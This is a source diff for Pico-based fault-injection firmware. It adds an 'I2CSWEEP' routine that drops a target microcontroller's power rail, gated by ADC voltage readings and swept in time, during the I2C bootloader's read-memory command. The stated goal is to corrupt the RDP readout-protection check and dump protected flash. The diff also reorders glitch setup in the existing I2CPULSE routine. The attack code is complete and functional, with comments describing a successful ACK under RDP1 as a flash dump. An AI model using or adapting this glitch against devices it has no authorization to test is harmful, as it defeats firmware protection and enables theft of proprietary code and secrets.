@@ -4182,7 +4182,11 @@ static uint16_t i2cgate_thresh_raw;     // ADC counts (mv*4095/3300), NOT volts
 static uint16_t i2cgate_vmin_raw;
 static uint32_t i2cgate_dip_us;
 static uint32_t i2cgate_dwell_us = 50;   // extra LOW dwell after threshold hit
+static uint32_t i2cgate_pause_us = 0;    // delay from the anchor (ACK slot) to the
+                                         // rail-cut — swept by I2CSWEEP to walk the
+                                         // dip across rdp_locked(); 0 = fire at once
 static void i2cgate_dip_hook(void) {
+    if (i2cgate_pause_us) busy_wait_us(i2cgate_pause_us);  // anchor -> dip delay
     uint64_t t0 = time_us_64();
     gpio_set_dir(POWER_PIN2, GPIO_IN);  gpio_set_dir(POWER_PIN3, GPIO_IN);
     gpio_disable_pulls(POWER_PIN2);     gpio_disable_pulls(POWER_PIN3);
@@ -4349,6 +4353,132 @@ void target_power_i2cgate(uint32_t attempts, uint32_t vmin_mv) {
     } else {
         uart_cli_send("I2CGATE: no corrupted checks yet at this depth/timing\r\n");
     }
+}
+
+// ============================================================================
+// I2CSWEEP — pause-swept ADC-gated rail-cut across the RDP check.
+//
+// I2CGATE reaches the corrupting depth (~2.1-2.28V, ADC-gated) but fires at only
+// three fixed frame anchors; I2CPULSE sweeps the delay with 6.67ns resolution
+// but its open-loop PIO pulse is depth-capped at the shallow divider floor
+// (~2.7V) and never corrupts (bench-proven: 183-shot sweep, 0 NACK/0 BOR). This
+// merges the two: fire the ADC-gated dip from the cmd-byte ACK-slot anchor
+// (i2c_bl_send_cmd_ackhook, earliest trustworthy anchor) after a swept pause, so
+// the corrupting dip walks across dispatch + rdp_locked() + the verdict.
+//
+// Resolution is floored by the dip's own width (~us-scale collapse+restore), so
+// this LOCATES the sensitive band rather than resolving the ~600ns verdict.
+//
+// Classification (same validity gate as I2CGATE, see rdp-payload-check):
+//   RDP0: ACK + non-FF marker read = clean pass (data path proven);
+//         dipped-NACK = the dip CORRUPTED the check (calibration hit, window).
+//   RDP1: ACK + non-FF read = GATE BYPASSED = flash dump; NACK = normal gated.
+// ============================================================================
+void target_power_i2csweep(uint32_t attempts, uint32_t pause_lo, uint32_t pause_hi,
+                           uint32_t pause_step, uint32_t vmin_mv) {
+    extern bool i2c_bl_send_cmd_raw(uint8_t a, uint8_t cmd);
+    extern bool i2c_bl_send_cmd_ackhook(uint8_t a, uint8_t cmd, void (*h)(void));
+    if (power_group_glitch_blocked()) return;
+    if (attempts == 0) attempts = 1;
+    if (attempts > 20000) attempts = 20000;
+    if (pause_step == 0) pause_step = 1;
+    if (pause_hi < pause_lo) pause_hi = pause_lo;
+    float v_threshold = (vmin_mv ? vmin_mv : 2200) / 1000.0f;
+    uint8_t a = I2C_BL_ADDR7_DEFAULT;
+    uint32_t npoints = (pause_hi - pause_lo) / pause_step + 1;
+
+    uart_cli_printf("I2CSWEEP: ADC-gated dip (%.2fV) swept pause %lu..%luus step %luus (%lu points), %lu shots\r\n",
+                    v_threshold, (unsigned long)pause_lo, (unsigned long)pause_hi,
+                    (unsigned long)pause_step, (unsigned long)npoints, (unsigned long)attempts);
+
+    // entry on FULL power (the dip geometry is only claimed per-shot inside the
+    // hook), then warm-up: the first frame after entry+GET always cold-NACKs.
+    target_power_ensure_on();
+    i2c_bl_enter();
+    sleep_ms(60);
+    if (!i2c_bl_get(a)) {
+        uart_cli_send("ERROR: I2CSWEEP: bootloader not responding (GET failed)\r\n");
+        return;
+    }
+    i2c_bl_send_cmd_raw(a, 0x02);
+    sleep_ms(5);
+
+    uint32_t ack_wins = 0, nack = 0, nack_nodip = 0, addr_fail = 0;
+    uint32_t reads_blank_ff = 0, reads_nonff = 0, read_fail = 0, reentries = 0;
+    uint32_t hit_pause_lo = 0, hit_pause_hi = 0; bool any_hit = false;
+
+    for (uint32_t i = 0; i < attempts; i++) {
+        uint32_t pause = pause_lo + (i % npoints) * pause_step;
+        // per-shot dip state (mirror I2CGATE)
+        i2cgate_pause_us = pause;
+        i2cgate_dwell_us = 0;        // minimal dwell -> narrowest notch -> best timing
+        i2cgate_vmin_raw = 4095;
+        i2cgate_dip_us = 0;
+        i2cgate_thresh_raw = (uint16_t)((uint32_t)(v_threshold * 1000.0f) * 4095u / 3300u);
+        adc_power_init();
+        adc_select_input(ADC_POWER_CHAN);
+        gpio_init(SWD_NRST_PIN); gpio_set_dir(SWD_NRST_PIN, GPIO_IN); gpio_pull_up(SWD_NRST_PIN);
+
+        bool addr_ok = i2c_bl_send_cmd_ackhook(a, 0x11, i2cgate_dip_hook);
+        uint16_t vmin_raw = i2cgate_vmin_raw;
+        uint32_t dip_us = i2cgate_dip_us;
+
+        bool verdict = false;
+        bool bus_alive = addr_ok && i2c_bl_wait_status(a, 100, &verdict);
+        if (!addr_ok || !bus_alive) {
+            addr_fail++; reentries++;
+            i2c_bl_enter(); sleep_ms(60);
+            i2c_bl_send_cmd_raw(a, 0x02); sleep_ms(5);
+            continue;
+        }
+
+        bool dipped = (vmin_raw <= i2cgate_thresh_raw + 64);
+
+        if (verdict) {
+            ack_wins++;
+            uint8_t data[16] = {0};
+            if (i2c_bl_read_frames(a, 0x08000000u, data, 16)) {
+                bool allff = true;
+                for (int j = 0; j < 16; j++) if (data[j] != 0xFF) allff = false;
+                if (allff) reads_blank_ff++; else reads_nonff++;
+                uart_cli_printf("  [%lu] pause %luus dip %.2fV %luus: ACK + READ: %02X %02X %02X %02X %02X %02X %02X %02X%s\r\n",
+                                (unsigned long)i + 1, (unsigned long)pause, vmin_raw * 3.3f / 4095.0f,
+                                (unsigned long)dip_us, data[0], data[1], data[2], data[3],
+                                data[4], data[5], data[6], data[7],
+                                allff ? "  (all-FF: INCONCLUSIVE)" : "  *** NON-FF (real content) ***");
+            } else {
+                read_fail++;
+                uart_cli_printf("  [%lu] pause %luus dip %.2fV: ACK but read frames failed\r\n",
+                                (unsigned long)i + 1, (unsigned long)pause, vmin_raw * 3.3f / 4095.0f);
+            }
+        } else {
+            if (dipped) {
+                nack++;
+                if (!any_hit) { hit_pause_lo = hit_pause_hi = pause; any_hit = true; }
+                else { if (pause < hit_pause_lo) hit_pause_lo = pause;
+                       if (pause > hit_pause_hi) hit_pause_hi = pause; }
+                uart_cli_printf("  [%lu] pause %luus dip %.2fV %luus: NACK (check corrupted? RDP0=HIT / RDP1=gated)\r\n",
+                                (unsigned long)i + 1, (unsigned long)pause, vmin_raw * 3.3f / 4095.0f,
+                                (unsigned long)dip_us);
+            } else {
+                nack_nodip++;
+            }
+        }
+    }
+    i2cgate_pause_us = 0;    // clear the global for other callers
+    i2cgate_dwell_us = 50;
+
+    uart_cli_printf("I2CSWEEP: %lu shots — ACK %lu (non-FF/real %lu, all-FF %lu, read-fail %lu), NACK-on-dip %lu, NACK-no-dip %lu, bus-dead %lu (%lu re-entries)\r\n",
+                    (unsigned long)attempts, (unsigned long)ack_wins, (unsigned long)reads_nonff,
+                    (unsigned long)reads_blank_ff, (unsigned long)read_fail, (unsigned long)nack,
+                    (unsigned long)nack_nodip, (unsigned long)addr_fail, (unsigned long)reentries);
+    if (reads_nonff == 0)
+        uart_cli_send("I2CSWEEP: WARNING — zero non-FF reads: data path NOT proven (RDP0 marker expected).\r\n");
+    if (nack > 0)
+        uart_cli_printf("I2CSWEEP: dipped-NACK across pause %lu..%luus (RDP0=corrupting window; RDP1=gated, not a bypass)\r\n",
+                        (unsigned long)hit_pause_lo, (unsigned long)hit_pause_hi);
+    else
+        uart_cli_send("I2CSWEEP: no corrupted checks at any pause/this depth\r\n");
 }
 
 // ============================================================================
@@ -4578,12 +4708,10 @@ void target_power_i2cpulse(uint32_t attempts, uint32_t pause_lo, uint32_t pause_
                     (unsigned long)pause_lo, (unsigned long)pause_hi, (unsigned long)pause_step,
                     (unsigned long)width_cycles, (unsigned long)attempts);
 
-    if (!i2cpulse_start(width_cycles)) {
-        uart_cli_send("ERROR: I2CPULSE: SM start failed (EXTERNAL mode or ARMED?)\r\n");
-        return;
-    }
-
-    // entry: boot the target into the I2C bootloader
+    // entry FIRST, on full power. The pulse rail-sink geometry (i2cpulse_start ->
+    // i2cpulse_reattach: GP10 PIO sink, GP11 released, GP12 lone source) starves
+    // the rail, so the slave can't ACK its address and GET fails ("bootloader not
+    // responding"). Boot the bootloader on full power, THEN claim the geometry.
     target_power_ensure_on();
     i2c_bl_enter();
     sleep_ms(60);
@@ -4599,11 +4727,14 @@ void target_power_i2cpulse(uint32_t attempts, uint32_t pause_lo, uint32_t pause_
     i2c_bl_send_cmd_raw(a, 0x02);
     sleep_ms(5);
 
-    // NOW claim the pulse geometry. Must be AFTER the entry sequence:
-    // power_drive() re-drives all three gang pins as SIO outputs, undoing the
-    // release done in i2cpulse_start — the pulse would sink GP10 against two
-    // live 12mA sources (bench-proven sag floor ~2.87V, useless).
-    i2cpulse_reattach();
+    // NOW claim the pulse geometry (SM + rail-sink pins), AFTER entry+GET+warm-up
+    // ran on full power. power_drive() in the entry path re-drives all three gang
+    // pins as SIO outputs, so the claim must come after it. i2cpulse_start() calls
+    // i2cpulse_reattach() internally to grab GP10/11/12 for the PIO sink.
+    if (!i2cpulse_start(width_cycles)) {
+        uart_cli_send("ERROR: I2CPULSE: SM start failed (EXTERNAL mode or ARMED?)\r\n");
+        return;
+    }
 
     // See I2CGATE: all-0xFF is INCONCLUSIVE, non-FF is the only meaningful read.
     uint32_t ack_wins = 0, nack = 0, addr_fail = 0;
